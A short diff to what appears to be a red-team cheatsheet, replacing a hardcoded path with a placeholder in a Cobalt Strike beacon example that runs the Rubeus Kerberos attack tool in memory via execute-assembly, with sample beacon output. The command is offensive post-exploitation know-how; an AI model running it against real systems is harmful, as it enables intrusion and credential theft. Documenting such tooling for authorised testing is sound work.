@@ -188,7 +188,7 @@ Require:
 
 ```powershell
 beacon > execute-assembly [/path/to/script.exe] [arguments]
-beacon > execute-assembly /home/audit/Rubeus.exe
+beacon > execute-assembly <WORKDIR>/Rubeus.exe
 [*] Tasked beacon to run .NET program: Rubeus.exe
 [+] host called home, sent: 318507 bytes
 [+] received output:
